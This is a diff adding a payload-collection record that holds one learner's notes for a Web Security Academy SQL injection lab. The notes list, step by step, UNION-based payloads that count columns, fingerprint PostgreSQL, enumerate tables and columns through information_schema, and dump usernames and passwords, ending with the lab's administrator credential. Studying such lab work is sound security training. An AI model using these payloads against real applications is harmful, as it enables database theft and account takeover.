@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-09/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-09/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-09/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: d7371e9f2ec6c76b6d95a5fa2b817c56dca534ae6b27580a37372c86a2a52735
+ingest_hash: 5bfd6f9bd94a3c776d0e7c9a106435d52be03511f880c8064feb1c71bbb6ed3e
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #9 - SQL injection attack, listing the database contents on non-Oracle databases\n\nEnd Goals:\n- Determine the table that contains usernames and passwords\n- Determine the relevant columns\n- Output the content of the table\n- Login as the administrator user\n\nAnalysis:\n\n1. Find the number of columns\n' order by 3-- -> Internal server error\n3 - 1 = 2\n\n2. Find the data type of the columns\n' UNION select 'a', 'a'--\n-> both columns accept type text\n\n3. Version of the database\n' UNION SELECT @@version, NULL-- -> not Microsoft\n' UNION SELECT version(), NULL-- -> 200 OK\nPostgreSQL 11.11 (Debian 11.11-1.pgdg90+1)\n\n4. Output the list of table names in the database\n\n' UNION SELECT table_name, NULL FROM information_schema.tables--\n\nusers_xacgsm\n\n5. Output the column names of the table\n\n' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name = 'users_xacgsm'--\n\nusername_pxqwui\npassword_bfvoxs\n\n6. Output the usernames and passwords\n\n' UNION select username_pxqwui, password_bfvoxs from users_xacgsm--\n\nadministrator\n9g91jpytvv5c091xpjxc\n\nscript.py <url> "
